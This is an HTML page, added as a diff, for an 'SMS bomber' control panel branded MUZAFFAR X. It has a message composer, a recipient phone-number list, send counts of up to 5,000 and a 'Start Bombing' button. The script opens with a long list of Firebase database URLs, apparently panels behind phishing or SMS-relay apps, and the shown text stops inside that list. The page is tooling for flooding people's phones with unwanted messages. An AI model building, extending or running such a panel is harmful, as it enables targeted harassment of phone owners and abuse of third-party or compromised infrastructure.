@@ -1,0 +1,1808 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="theme-color" content="#08070e">
+<title>MUZAFFAR X · Bomber Panel</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=DM+Sans:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+:root {
+  --bg: #08070e;
+  --panel: #11101b;
+  --panel2: #151323;
+  --line: rgba(180, 164, 255, .13);
+  --text: #f4f1ff;
+  --muted: #918ba9;
+  --purple: #8b5cf6;
+  --violet: #6d45ee;
+  --cyan: #55c7ff;
+  --green: #36d99a;
+  --amber: #f4bd57;
+  --red: #ff7188;
+  --radius: 22px;
+  --shadow: 0 24px 70px rgba(0, 0, 0, .42);
+}
+
+* { box-sizing: border-box; }
+html { scroll-behavior: smooth; }
+
+body {
+  margin: 0; min-height: 100vh; padding: 28px 16px 42px; color: var(--text);
+  font-family: "DM Sans", sans-serif;
+  background:
+    radial-gradient(ellipse 700px 420px at 50% -12%, rgba(109, 69, 238, .22), transparent 70%),
+    radial-gradient(ellipse 500px 360px at 100% 75%, rgba(55, 130, 255, .08), transparent 72%),
+    var(--bg);
+  -webkit-font-smoothing: antialiased;
+}
+
+body::before {
+  content: ""; position: fixed; inset: 0; pointer-events: none; opacity: .18;
+  background-image: linear-gradient(rgba(255, 255, 255, .025) 1px, transparent 1px), linear-gradient(90deg, rgba(255, 255, 255, .025) 1px, transparent 1px);
+  background-size: 44px 44px;
+  mask-image: linear-gradient(to bottom, #000, transparent 85%);
+  -webkit-mask-image: linear-gradient(to bottom, #000, transparent 85%);
+}
+
+button, textarea, input, select { font: inherit; }
+button { cursor: pointer; }
+button:focus-visible, textarea:focus-visible, input:focus-visible { outline: 2px solid #a78bfa; outline-offset: 3px; }
+
+.shell { width: min(100%, 800px); margin: auto; position: relative; }
+
+/* ── Header ── */
+.topbar { display: flex; align-items: center; justify-content: space-between; gap: 16px; margin: 0 2px 20px; }
+.brand { display: flex; align-items: center; gap: 12px; }
+.brand-mark { width: 44px; height: 44px; display: grid; place-items: center; border: 1px solid rgba(167, 139, 250, .35); border-radius: 15px; background: linear-gradient(145deg, #29204b, #151225); box-shadow: 0 8px 28px rgba(109, 69, 238, .22); font-size: 22px; }
+.brand-name { font-weight: 800; letter-spacing: .04em; font-size: 14px; }
+.brand-sub { font-size: 11px; color: var(--muted); margin-top: 2px; }
+.live-pill { display: flex; align-items: center; gap: 8px; padding: 9px 13px; border: 1px solid rgba(54, 217, 154, .2); border-radius: 999px; background: rgba(54, 217, 154, .07); color: #70e8b8; font-size: 11px; font-weight: 700; letter-spacing: .04em; }
+.live-dot { width: 7px; height: 7px; border-radius: 50%; background: var(--green); box-shadow: 0 0 12px var(--green); animation: pulse 2s infinite; }
+@keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: .4; } }
+
+/* ── Hero ── */
+.hero { position: relative; overflow: hidden; padding: 27px 28px; border: 1px solid rgba(157, 124, 255, .28); border-radius: 26px; background: linear-gradient(112deg, rgba(53, 34, 106, .78), rgba(20, 17, 39, .94) 58%, rgba(16, 17, 35, .96)); box-shadow: var(--shadow); margin-bottom: 17px; }
+.hero::before, .hero::after { content: ""; position: absolute; width: 230px; height: 230px; border: 1px solid rgba(177, 147, 255, .13); border-radius: 50%; right: -65px; top: -130px; box-shadow: 0 0 0 24px rgba(177, 147, 255, .025), 0 0 0 50px rgba(177, 147, 255, .02); }
+.hero::after { width: 150px; height: 150px; right: 25px; top: -100px; }
+.hero-content { position: relative; z-index: 1; display: flex; align-items: center; justify-content: space-between; gap: 20px; }
+.eyebrow { color: #c3adff; font-size: 10px; font-weight: 800; letter-spacing: .18em; text-transform: uppercase; margin-bottom: 9px; }
+h1 { font-size: clamp(23px, 5vw, 34px); line-height: 1.1; letter-spacing: -.045em; margin: 0; font-weight: 800; }
+h1 span { background: linear-gradient(90deg, #c4a7ff, #8f83ff, #67d5ff); background-clip: text; -webkit-background-clip: text; color: transparent; }
+.hero-copy { color: #b4abc9; font-size: 13px; margin: 10px 0 0; }
+.hero-icon { flex: 0 0 86px; width: 86px; height: 86px; display: grid; place-items: center; border-radius: 26px; font-size: 42px; background: linear-gradient(145deg, rgba(154, 111, 255, .22), rgba(54, 39, 103, .25)); border: 1px solid rgba(190, 163, 255, .24); box-shadow: inset 0 1px rgba(255, 255, 255, .12), 0 0 45px rgba(128, 83, 255, .2); }
+
+/* ── Grid & Metrics ── */
+.grid { display: grid; grid-template-columns: repeat(4, 1fr); gap: 12px; margin-bottom: 17px; }
+.metric { padding: 16px 15px; border: 1px solid var(--line); border-radius: 18px; background: linear-gradient(160deg, rgba(27, 24, 43, .96), rgba(15, 14, 24, .96)); box-shadow: 0 12px 30px rgba(0, 0, 0, .15); min-width: 0; position: relative; overflow: hidden; }
+.metric::after { content: ''; position: absolute; bottom: 0; left: 0; width: 100%; height: 30%; background: linear-gradient(0deg, rgba(139,92,246,.05), transparent); pointer-events: none; }
+.metric-top { display: flex; align-items: center; justify-content: space-between; margin-bottom: 13px; }
+.metric-icon { width: 31px; height: 31px; border-radius: 11px; display: grid; place-items: center; background: rgba(139, 92, 246, .13); color: #bda6ff; font-size: 15px; }
+.metric-label { font-size: 10px; color: var(--muted); font-weight: 700; text-transform: uppercase; letter-spacing: .09em; }
+.metric-value { font-family: "JetBrains Mono", monospace; font-size: 22px; font-weight: 700; letter-spacing: -.06em; }
+.metric-note { font-size: 10px; color: #77718d; margin-top: 5px; }
+.metric.green .metric-value { color: var(--green); }
+.metric.blue .metric-value { color: var(--cyan); }
+.metric.red .metric-value { color: var(--red); }
+.metric.amber .metric-value { color: var(--amber); }
+
+/* ── Panels ── */
+.panel { border: 1px solid var(--line); border-radius: var(--radius); background: linear-gradient(155deg, rgba(24, 21, 39, .97), rgba(14, 13, 23, .98)); box-shadow: 0 16px 45px rgba(0, 0, 0, .2); padding: 20px; margin-bottom: 15px; }
+.panel-head { display: flex; align-items: center; justify-content: space-between; gap: 12px; margin-bottom: 17px; }
+.panel-title { display: flex; align-items: center; gap: 10px; font-size: 14px; font-weight: 800; letter-spacing: -.02em; }
+.panel-title .symbol { width: 34px; height: 34px; display: grid; place-items: center; border-radius: 12px; background: rgba(139, 92, 246, .14); color: #c2aaff; font-size: 16px; }
+.panel-caption { font-size: 11px; color: var(--muted); margin-top: 3px; }
+.tag { font-size: 10px; font-weight: 700; color: #bba5ff; padding: 6px 9px; border: 1px solid rgba(139, 92, 246, .22); border-radius: 999px; background: rgba(139, 92, 246, .08); }
+
+/* ── Form Elements ── */
+.field-label { display: block; color: #a7a0bb; font-size: 11px; font-weight: 700; margin: 0 0 8px 2px; }
+textarea, input[type="text"] { width: 100%; background: #0b0a12; color: var(--text); border: 1px solid rgba(173, 155, 230, .14); border-radius: 15px; padding: 14px 15px; font: 12px/1.7 "JetBrains Mono", monospace; transition: border .2s, box-shadow .2s; outline: none; }
+textarea { min-height: 92px; resize: vertical; }
+input[type="text"] { font-family: 'DM Sans', sans-serif; font-size: 13px; padding: 12px 15px; }
+textarea::placeholder, input::placeholder { color: #59546b; }
+textarea:focus, input:focus { border-color: rgba(167, 139, 250, .55); box-shadow: 0 0 0 4px rgba(139, 92, 246, .09); }
+.field-foot { display: flex; justify-content: space-between; gap: 10px; color: #77718d; font-size: 10px; margin-top: 8px; }
+
+/* ── Chips (Send Count) ── */
+.chips-grid { display: grid; grid-template-columns: repeat(4, 1fr); gap: 8px; margin-bottom: 8px; }
+.chip { background: #0b0a12; border: 1px solid var(--line); color: var(--muted); padding: 10px 0; border-radius: 12px; font-size: 12px; font-weight: 700; transition: 0.2s; font-family: 'JetBrains Mono', monospace; text-align: center; }
+.chip:hover { border-color: rgba(167, 139, 250, .4); color: var(--text); transform: translateY(-1px); }
+.chip.active { background: linear-gradient(135deg, #7c3aed, #6366f1); color: #fff; border-color: transparent; box-shadow: 0 6px 16px rgba(109,69,238,.3); }
+
+/* ── Buttons ── */
+.controls-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+.btn-primary { width: 100%; padding: 14px; border-radius: 14px; border: 1px solid rgba(167,139,250,.3); background: linear-gradient(135deg, #7c3aed, #6366f1); color: #fff; font-size: 13px; font-weight: 700; display: flex; justify-content: center; align-items: center; gap: 8px; transition: 0.2s; box-shadow: 0 10px 20px rgba(109,69,238,.25); }
+.btn-primary:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 14px 28px rgba(109,69,238,.4); border-color: rgba(167,139,250,.6); }
+.btn-primary:disabled { opacity: 0.4; cursor: not-allowed; transform: none; box-shadow: none; }
+.btn-secondary { width: 100%; padding: 14px; border-radius: 14px; border: 1px solid var(--line); background: rgba(255,255,255,.03); color: var(--text); font-size: 13px; font-weight: 700; display: flex; justify-content: center; align-items: center; gap: 8px; transition: 0.2s; }
+.btn-secondary:hover:not(:disabled) { background: rgba(255,113,136,.1); border-color: rgba(255,113,136,.3); color: #ff9ba9; }
+.btn-secondary:disabled { opacity: 0.3; cursor: not-allowed; }
+.btn-clear { padding: 9px 14px; background: transparent; border: 1px solid rgba(255,113,136,.2); color: #ff7188; border-radius: 10px; font-size: 11px; font-weight: 700; transition: 0.2s; }
+.btn-clear:hover { background: rgba(255,113,136,.1); }
+.spinner { width: 14px; height: 14px; border: 2px solid rgba(255,255,255,.3); border-top-color: #fff; border-radius: 50%; animation: spin .7s linear infinite; }
+@keyframes spin { to { transform: rotate(360deg); } }
+
+/* ── Progress ── */
+.progress-head { display: flex; justify-content: space-between; align-items: center; font-size: 11px; color: #aaa3bd; font-weight: 700; margin-bottom: 10px; }
+.progress-head strong { font-family: "JetBrains Mono", monospace; color: #c4adff; }
+.progress-track { height: 8px; border-radius: 99px; background: #08070e; border: 1px solid rgba(255,255,255,.05); overflow: hidden; position: relative; }
+.progress-fill { width: 0; height: 100%; border-radius: 99px; background: linear-gradient(90deg, #7650ed, #a16bff, #65cfff); box-shadow: 0 0 15px rgba(139, 92, 246, .5); transition: width 0.2s ease-out; position: relative; }
+.progress-fill::after { content: ''; position: absolute; inset: 0; background: linear-gradient(90deg, transparent, rgba(255,255,255,.3), transparent); animation: shimmer 2s infinite; }
+@keyframes shimmer { 0% { transform: translateX(-100%); } 100% { transform: translateX(100%); } }
+
+/* ── Status & Logs ── */
+.status-box { display: flex; align-items: center; gap: 10px; padding: 13px 14px; border: 1px solid rgba(173, 155, 230, .12); border-radius: 14px; background: rgba(5, 5, 10, .42); color: #aaa4bd; font-size: 11px; line-height: 1.5; margin-top: 14px; font-family: "JetBrains Mono", monospace; }
+.status-box b { color: #c4adff; }
+.status-box .check { font-size: 16px; color: var(--green); text-shadow: 0 0 8px rgba(54,217,154,.5); }
+.log-container { max-height: 120px; overflow-y: auto; display: flex; flex-direction: column; gap: 6px; margin-top: 10px; padding-right: 4px; }
+.log-container::-webkit-scrollbar { width: 4px; }
+.log-container::-webkit-scrollbar-thumb { background: #252b38; border-radius: 10px; }
+.log-item { padding: 8px 12px; background: rgba(255,255,255,.02); border-left: 2px solid var(--purple); border-radius: 6px; font-size: 10.5px; font-family: "JetBrains Mono", monospace; color: var(--muted); display: flex; gap: 8px; animation: slideIn .3s ease-out; }
+@keyframes slideIn { from { opacity: 0; transform: translateY(-4px); } to { opacity: 1; transform: translateY(0); } }
+.log-item.err { border-left-color: var(--red); color: #fca5a5; }
+.log-item.ok { border-left-color: var(--green); color: #6ee7b7; }
+.log-item.info { border-left-color: var(--cyan); color: #93c5fd; }
+.log-item .t { color: var(--text-dark); flex-shrink: 0; font-size: 9.5px; padding-top: 1px; opacity: 0.5; }
+
+/* ── Rating Section ── */
+.rating-section { display: flex; flex-direction: column; align-items: center; text-align: center; padding: 24px 20px; border: 1px solid rgba(244, 189, 87, .2); border-radius: var(--radius); background: linear-gradient(155deg, rgba(39, 30, 23, .97), rgba(20, 16, 14, .98)); margin-bottom: 15px; box-shadow: 0 16px 45px rgba(0,0,0,.2); }
+.rating-title { font-size: 15px; font-weight: 800; margin-bottom: 4px; display: flex; align-items: center; gap: 8px; color: #f4bd57; }
+.rating-desc { font-size: 11px; color: var(--muted); margin-bottom: 16px; }
+.stars-container { display: flex; gap: 10px; margin-bottom: 16px; }
+.star { font-size: 32px; color: #2d2b3d; cursor: pointer; transition: 0.2s; user-select: none; filter: drop-shadow(0 2px 4px rgba(0,0,0,0.3)); }
+.star.active { color: #f4bd57; text-shadow: 0 0 15px rgba(244,189,87,.5); transform: scale(1.1); }
+.star:hover { transform: scale(1.2); }
+.feedback-input { display: flex; gap: 10px; width: 100%; max-width: 500px; }
+.feedback-input input { flex: 1; background: #0b0a12; border: 1px solid rgba(244, 189, 87, .15); border-radius: 12px; padding: 12px 15px; font-family: 'DM Sans', sans-serif; font-size: 12px; color: var(--text); }
+.feedback-input input:focus { border-color: rgba(244, 189, 87, .4); box-shadow: 0 0 0 3px rgba(244,189,87,.08); }
+.btn-submit { padding: 12px 20px; border-radius: 12px; border: none; background: linear-gradient(135deg, #f4bd57, #d97706); color: #1a120b; font-weight: 800; font-size: 12px; cursor: pointer; transition: 0.2s; }
+.btn-submit:hover { transform: translateY(-1px); box-shadow: 0 8px 16px rgba(244,189,87,.3); }
+.rating-result { display: flex; align-items: center; gap: 8px; margin-top: 12px; font-size: 12px; font-weight: 600; color: #70e8b8; background: rgba(54, 217, 154, .1); padding: 8px 16px; border-radius: 99px; border: 1px solid rgba(54, 217, 154, .2); }
+.rating-result.hidden { display: none; }
+
+/* ── Footer & Telegram ── */
+.footer { display: flex; flex-direction: column; align-items: center; gap: 16px; padding: 24px 0 10px; }
+.tg-btn-large { display: flex; align-items: center; justify-content: center; gap: 12px; width: 100%; max-width: 400px; padding: 18px; border-radius: 16px; background: linear-gradient(135deg, #229ED9, #1c8bc4); color: #fff; text-decoration: none; font-weight: 800; font-size: 15px; letter-spacing: .3px; box-shadow: 0 12px 30px rgba(34, 158, 217, .3); transition: 0.25s; border: 1px solid rgba(255,255,255,.15); }
+.tg-btn-large:hover { transform: translateY(-3px); box-shadow: 0 18px 40px rgba(34, 158, 217, .5); filter: brightness(1.1); }
+.tg-btn-large svg { width: 24px; height: 24px; fill: currentColor; }
+.footer-text { display: flex; align-items: center; justify-content: center; gap: 8px; color: #6e6881; font-size: 11px; margin-top: 4px; }
+
+/* ── Toast ── */
+.toast { position: fixed; bottom: 24px; right: 24px; z-index: 9999; padding: 14px 24px; border-radius: 12px; background: rgba(15,18,26,0.95); backdrop-filter: blur(10px); color: #fff; font-size: 13px; font-weight: 600; border: 1px solid rgba(139,92,246,0.4); box-shadow: 0 20px 40px rgba(0,0,0,0.5); opacity: 0; transform: translateY(20px); transition: 0.3s; pointer-events: none; }
+.toast.show { opacity: 1; transform: translateY(0); }
+
+/* ── Responsive ── */
+@media (max-width: 620px) {
+  body { padding: 17px 11px 28px; }
+  .hero { padding: 23px 20px; }
+  .grid { grid-template-columns: repeat(2, 1fr); gap: 9px; }
+  .metric { padding: 14px; }
+  .metric-value { font-size: 20px; }
+  .panel { padding: 16px; }
+  .hero-icon { width: 68px; height: 68px; flex-basis: 68px; border-radius: 21px; font-size: 33px; }
+  .chips-grid { grid-template-columns: repeat(2, 1fr); }
+  .feedback-input { flex-direction: column; }
+}
+@media (max-width: 390px) {
+  .hero-content { align-items: flex-start; }
+  .hero-icon { width: 54px; height: 54px; flex-basis: 54px; font-size: 27px; }
+  .controls-grid { grid-template-columns: 1fr; }
+  .brand-name { font-size: 12px; }
+  .live-pill { font-size: 9px; padding: 8px 10px; }
+  .tg-btn-large { font-size: 13px; padding: 16px; }
+}
+@media (prefers-reduced-motion: no-preference) {
+  .panel, .metric, .hero, .rating-section { animation: rise .55s both; }
+  .metric:nth-child(2) { animation-delay: .05s; }
+  .metric:nth-child(3) { animation-delay: .1s; }
+  .metric:nth-child(4) { animation-delay: .15s; }
+  @keyframes rise { from { opacity: 0; transform: translateY(9px); } to { opacity: 1; transform: translateY(0); } }
+}
+</style>
+</head>
+<body>
+<main class="shell">
+  <!-- Header -->
+  <header class="topbar">
+    <div class="brand">
+      <div class="brand-mark">✦</div>
+      <div>
+        <div class="brand-name">MUZAFFAR X BOMB</div>
+        <div class="brand-sub">Bomber dashboard · Overview</div>
+      </div>
+    </div>
+    <div class="live-pill"><span class="live-dot"></span> SYSTEM ONLINE</div>
+  </header>
+
+  <!-- Hero -->
+  <section class="hero">
+    <div class="hero-content">
+      <div>
+        <div class="eyebrow">CONTROL CENTER</div>
+        <h1>MUZAFFAR X <span>BOMBER</span></h1>
+        <p class="hero-copy">High-speed messaging engine with auto-retry.</p>
+      </div>
+      <div class="hero-icon" aria-hidden="true">💣</div>
+    </div>
+  </section>
+
+  <!-- Stats -->
+  <section class="grid" aria-label="Overview metrics">
+    <article class="metric blue">
+      <div class="metric-top"><span class="metric-label">MUZAFFARices</span><span class="metric-icon">📱</span></div>
+      <div class="metric-value" id="statDevices">0</div>
+      <div class="metric-note">Online gateway nodes</div>
+    </article>
+    <article class="metric green">
+      <div class="metric-top"><span class="metric-label">Sent</span><span class="metric-icon">✓</span></div>
+      <div class="metric-value" id="statMessages">0</div>
+      <div class="metric-note">Successful deliveries</div>
+    </article>
+    <article class="metric red">
+      <div class="metric-top"><span class="metric-label">Failed</span><span class="metric-icon">!</span></div>
+      <div class="metric-value" id="qFailStat">0</div>
+      <div class="metric-note">Needs review</div>
+    </article>
+    <article class="metric amber">
+      <div class="metric-top"><span class="metric-label">Speed</span><span class="metric-icon">⚡</span></div>
+      <div class="metric-value" id="qSpeedStat">0/s</div>
+      <div class="metric-note">Real-time throughput</div>
+    </article>
+  </section>
+
+  <!-- Send Count (Restored) -->
+  <section class="panel">
+    <div class="panel-head">
+      <div>
+        <div class="panel-title"><span class="symbol">🎯</span> Send Count</div>
+        <div class="panel-caption">Select the number of messages to send</div>
+      </div>
+      <span class="tag active" id="targetTag">100</span>
+    </div>
+    <div class="chips-grid" id="chips">
+      <button class="chip active" data-count="100">100</button>
+      <button class="chip" data-count="500">500</button>
+      <button class="chip" data-count="1000">1K</button>
+      <button class="chip" data-count="5000">5K</button>
+    </div>
+  </section>
+
+  <!-- Message Composer -->
+  <section class="panel">
+    <div class="panel-head">
+      <div>
+        <div class="panel-title"><span class="symbol">✉</span> Message composer</div>
+        <div class="panel-caption">Write the payload to broadcast</div>
+      </div>
+      <span class="tag">TARGET</span>
+    </div>
+    <label class="field-label" for="msgInput">MESSAGE CONTENT</label>
+    <textarea id="msgInput" maxlength="1000" placeholder="Type your message here... Use {num} for dynamic number insertion."></textarea>
+    <div class="field-foot">
+      <span>Keep messages clear and impactful.</span>
+      <span id="msgCount">0 / 1000</span>
+    </div>
+  </section>
+
+  <!-- Recipients -->
+  <section class="panel">
+    <div class="panel-head">
+      <div>
+        <div class="panel-title"><span class="symbol">📞</span> Recipient numbers</div>
+        <div class="panel-caption">One number per line or comma-separated</div>
+      </div>
+      <div style="display:flex; align-items:center; gap:10px;">
+        <span class="tag" id="numCount" style="background:rgba(54,217,154,.1); border-color:rgba(54,217,154,.2); color:#70e8b8;">0 Valid</span>
+        <button class="btn-clear" id="clearBtn">Clear</button>
+      </div>
+    </div>
+    <textarea id="numbersInput" style="min-height: 80px;" placeholder="9876543210&#10;+91 91234 56789&#10;919000011111, 918888822222"></textarea>
+  </section>
+
+  <!-- Actions & Progress -->
+  <section class="panel">
+    <div class="panel-head">
+      <div>
+        <div class="panel-title"><span class="symbol">⚙</span> Execution control</div>
+        <div class="panel-caption">Start or stop the bombing sequence</div>
+      </div>
+      <span class="tag" id="statusTag">IDLE</span>
+    </div>
+    
+    <div class="controls-grid" style="margin-bottom: 20px;">
+      <button class="btn-primary" id="startBtn">🚀 Start Bombing</button>
+      <button class="btn-secondary" id="stopBtn" disabled>■ Stop</button>
+    </div>
+
+    <div class="progress-head">
+      <span>Overall progress</span>
+      <strong id="progressPct">0%</strong>
+    </div>
+    <div class="progress-track">
+      <div class="progress-fill" id="progressBar"></div>
+    </div>
+    
+    <div class="status-box" id="statusBox">
+      <span class="check">●</span>
+      <span id="statusText">System ready. Waiting for command...</span>
+    </div>
+    
+    <!-- Logs -->
+    <div class="log-container" id="log">
+      <!-- Injected via JS -->
+    </div>
+  </section>
+
+  <!-- Rating & Feedback Section -->
+  <section class="rating-section">
+    <div class="rating-title"><span>⭐</span> Rate Your Experience</div>
+    <div class="rating-desc">Your feedback helps us improve the panel</div>
+    
+    <div class="stars-container" id="starRating">
+      <span class="star" data-value="1">★</span>
+      <span class="star" data-value="2">★</span>
+      <span class="star" data-value="3">★</span>
+      <span class="star" data-value="4">★</span>
+      <span class="star" data-value="5">★</span>
+    </div>
+    
+    <div class="feedback-input">
+      <input type="text" id="feedbackText" placeholder="Tell us what you think (optional)..." maxlength="100" />
+      <button class="btn-submit" id="submitFeedback">Submit</button>
+    </div>
+
+    <div class="rating-result hidden" id="ratingResult">
+      <span>✅</span> <span id="ratingMsg">Thank you for your feedback!</span>
+    </div>
+  </section>
+
+  <!-- Footer -->
+  <footer class="footer">
+    <a href="https://t.me/smsbombgroup" target="_blank" rel="noopener" class="tg-btn-large">
+      <svg viewBox="0 0 24 24"><path d="M9.78 18.65l.28-4.23 7.68-6.92c.34-.31-.07-.46-.52-.19L7.74 13.3 3.64 12c-.88-.25-.89-.86.2-1.3l15.97-6.16c.73-.33 1.43.18 1.15 1.3l-2.72 12.81c-.19.91-.74 1.13-1.5.71L12.6 16.3l-1.99 1.93c-.23.23-.42.42-.83.42z"/></svg>
+      <span>Join Telegram · MUZAFFAR GROUP</span>
+    </a>
+    <div class="footer-text">
+      ✦ <span>MUZAFFAR </span> <span>·</span> <span>Designed for performance</span>
+    </div>
+  </footer>
+</main>
+
+<div class="toast" id="toast">✅ Ready</div>
+
+<script>
+'use strict';
+
+/* ═══════════════════════════════════════════════════════════════════════
+   🔥 FIREBASE URLS
+   ═══════════════════════════════════════════════════════════════════════ */
+const FIREBASE_URLS = `
+https://dhdhdg-default-rtdb.firebaseio.com
+https://go-is-if-default-rtdb.firebaseio.com
+https://pm-kisan-20-vgg-default-rtdb.firebaseio.com
+https://myadmin-38635-default-rtdb.firebaseio.com
+https://hello-61140-default-rtdb.firebaseio.com
+https://hello-61140-default-rtdb.firebaseio.com
+https://jamtara-a4fe8-default-rtdb.firebase
+https://pmkisantesting-default-rtdb.firebaseio.com
+https://suresh-63f74-default-rtdb.firebaseio.com
+ https://jujgjhgnghgv-default-rtdb.firebaseio.com
+https://rajenrsksk-default-rtdb.firebaseio.com
+https://sepmsky-default-rtdb.firebaseio.com
+https://aaaabbhhj-default-rtdb.firebaseio.com
+https://ujjpmkisan-default-rtdb.firebaseio.com
+https://tino53-default-rtdb.firebaseio.com
+https://rajo-ecc1c-default-rtdb.firebaseio.com
+https://sk-admin-v12-default-rtdb.firebaseio.com
+https://matrixpannel58-default-rtdb.firebaseio.com
+https://test-9d3d9-default-rtdb.firebaseio.com
+https://hospital-17-default-rtdb.firebaseio.com
+https://vishnu-49b77-default-rtdb.firebaseio.com
+https://e4turnament2-default-rtdb.firebaseio.com
+https://rahul-6e5ee-default-rtdb.firebaseio.com
+https://randi-a0d83-default-rtdb.firebaseio.com
+https://lalan-7c841-default-rtdb.firebaseio.com
+https://premium-12-default-rtdb.firebaseio.com
+https://vijay-4-default-rtdb.firebaseio.com
+https://gii02-82761-default-rtdb.firebaseio.com
+https://raja-cha-142-default-rtdb.firebaseio.com
+https://xxxxx-4c17d-default-rtdb.firebaseio.com
+https://taposh-194ca-default-rtdb.firebaseio.com
+https://buchhi-f688b-default-rtdb.firebaseio.com
+https://sk-admin-v-30-default-rtdb.firebaseio.com
+https://dhoni-ji-default-rtdb.firebaseio.com
+https://dk-panel-default-rtdb.firebaseio.com
+https://do-admin-v13-default-rtdb.firebaseio.com
+https://do-admin-v16-default-rtdb.firebaseio.com
+https://do-admin-v21-default-rtdb.firebaseio.com
+https://hydra-sex-default-rtdb.firebaseio.com
+https://mkdd02-default-rtdb.firebaseio.com
+mpariwan15-default-rtdb.firebaseio.com
+ bhaiandme-50c3f-default-rtdb.asia-southeast1.firebasedatabase.app
+ash134-8e675-default-rtdb.firebaseio.com
+ raja-d8ccf-default-rtdb.firebaseio.com
+rajeshkumar-5bceb-default-rtdb.firebaseio.com
+ravan-op-default-rtdb.firebaseio.com
+ chhotu-683da-default-rtdb.firebaseio.com
+deep-d2b6e-default-rtdb.firebaseio.com
+ sonu-new-c12c5-default-rtdb.firebaseio.com
+ mamos-9e840-default-rtdb.firebaseio.com
+ new-panel1-default-rtdb.firebaseio.com
+manishdas-62007-default-rtdb.firebaseio.com
+antubest-eab3d-default-rtdb.firebaseio.com
+https://raju72-64fa5-default-rtdb.firebaseio.com
+https://rajrutt7-29288-default-rtdb.firebaseio.com
+https://raj-admin-raj-default-rtdb.firebaseio.com
+https://vixenss-ddd2a-default-rtdb.firebaseio.com
+https://35.firebaseio.com
+https://4gym.firebaseio.com
+https://60.firebaseio.com
+https://dkking-9049b-default-rtdb.firebaseio.com
+https://e-challan-27-default-rtdb.firebaseio.com
+https://e-challan-28-default-rtdb.firebaseio.com
+https://fhim-5656f-default-rtdb.firebaseio.com
+https://intuiuiu-default-rtdb.firebaseio.com
+https://jamun2pannel-default-rtdb.firebaseio.com
+https://jeetlund-555f5-default-rtdb.firebaseio.com
+https://bihari-653c9-default-rtdb.firebaseio.com
+https://puja-admin-panel-30a82-default-rtdb.firebaseio.com
+https://sumit-1c42f-default-rtdb.firebaseio.com
+https://admin-projector-default-rtdb.firebaseio.com
+https://nnnnnn-fab6a-default-rtdb.firebaseio.com
+https://bikki-77fa3-default-rtdb.firebaseio.com
+https://rtochallan-apk-default-rtdb.firebaseio.com
+https://zone-7296d-default-rtdb.firebaseio.com
+https://suman-fead4-default-rtdb.firebaseio.com
+https://raja-cha-138-default-rtdb.firebaseio.com
+https://jddhh-2d245-default-rtdb.firebaseio.com
+https://saku-db0e9-default-rtdb.firebaseio.com
+https://pmyojana-7621e-default-rtdb.firebaseio.com
+https://johntheedoon-default-rtdb.firebaseio.com
+https://subhukk-d33a6-default-rtdb.firebaseio.com
+https://amanadmin-23d93-default-rtdb.firebaseio.com
+https://kishan-ce08c-default-rtdb.firebaseio.com
+https://aflatoon-189aa-default-rtdb.asia-southeast1.firebasedatabase.app
+https://yyyt-b3c34-default-rtdb.firebaseio.com
+https://ytiihgcvv7654-default-rtdb.firebaseio.com
+https://kumar-4d93e-default-rtdb.firebaseio.com
+https://admin-1327a-default-rtdb.firebaseio.com
+https://hazma-admin-4-default-rtdb.firebaseio.com
+https://babu-6d670-default-rtdb.firebaseio.com
+https://backkup-651ff-default-rtdb.firebaseio.com
+https://fcghhv-f5541-default-rtdb.firebaseio.com
+https://bakuptopi-default-rtdb.firebaseio.com
+https://rkdm-2e65f-default-rtdb.firebaseio.com
+https://liaroplundkitopi-default-rtdb.firebaseio.com
+https://mod-hack-a3a9a-default-rtdb.firebaseio.com
+https://jadv-cfb9b-default-rtdb.firebaseio.com
+https://pushpa-raj-60ec2-default-rtdb.firebaseio.com
+https://gang-e710f-default-rtdb.firebaseio.com
+https://hamza-admin-3-35346-default-rtdb.firebaseio.com
+https://neon-e4ce8-default-rtdb.firebaseio.com
+https://can12-7e4ec-default-rtdb.firebaseio.com
+https://murga-cd712-default-rtdb.firebaseio.com
+https://bookfjk-246b2-default-rtdb.firebaseio.com
+https://matrixpannel51-default-rtdb.firebaseio.com
+https://matrixpannel53-default-rtdb.firebaseio.com
+https://hshsjs-9415c-default-rtdb.firebaseio.com
+https://newhatyyy-default-rtdb.firebaseio.com
+https://hunter-d9ae3-default-rtdb.firebaseio.com
+https://rajdkraj-e60e9-default-rtdb.firebaseio.com
+https://waleeebbb-fc031-default-rtdb.firebaseio.com
+https://jjjjjjjjjj-f7e87-default-rtdb.firebaseio.com
+https://medlinebc-80708-default-rtdb.firebaseio.com
+https://arjun1-36862-default-rtdb.firebaseio.com
+https://raja-panell-default-rtdb.firebaseio.com
+https://ram-admin-setupp-default-rtdb.firebaseio.com
+https://khanpanel-c31a2-default-rtdb.firebaseio.com
+https://ghar-f1dfb-default-rtdb.firebaseio.com
+https://pawan-panel-7954b-default-rtdb.firebaseio.com
+https://rahu-d6f42-default-rtdb.firebaseio.com
+https://raju-24096-default-rtdb.firebaseio.com
+https://omg-firbase-default-rtdb.firebaseio.com
+https://poiyt-3f088-default-rtdb.firebaseio.com
+https://okok-2943d-default-rtdb.firebaseio.com
+https://ash-papa-default-rtdb.firebaseio.com
+https://assh-op-default-rtdb.firebaseio.com
+https://creed-panel-default-rtdb.firebaseio.com
+https://bandi-13-default-rtdb.firebaseio.com
+https://rtoadmin-49319-default-rtdb.firebaseio.com
+https://solodarling-a3ed8-default-rtdb.firebaseio.com
+https://ruhr-4da8f-default-rtdb.firebaseio.com
+https://ipl2025-62676-default-rtdb.firebaseio.com
+https://ram-yejdh-default-rtdb.firebaseio.com
+https://fuck-4a817-default-rtdb.firebaseio.com
+https://neru-e635f-default-rtdb.europe-west1.firebasedatabase.app
+https://sniper-comeback-default-rtdb.firebaseio.com
+https://e30jdjdmh-default-rtdb.firebaseio.com
+https://simausiwjjjw-default-rtdb.firebaseio.com
+https://abhi-7d1a4-default-rtdb.firebaseio.com
+https://adminpenal-bd78c-default-rtdb.firebaseio.com
+https://rajap-28fd4-default-rtdb.firebaseio.com
+https://styliish-e17de-default-rtdb.firebaseio.com
+https://rahuladmin-14f4e-default-rtdb.firebaseio.com
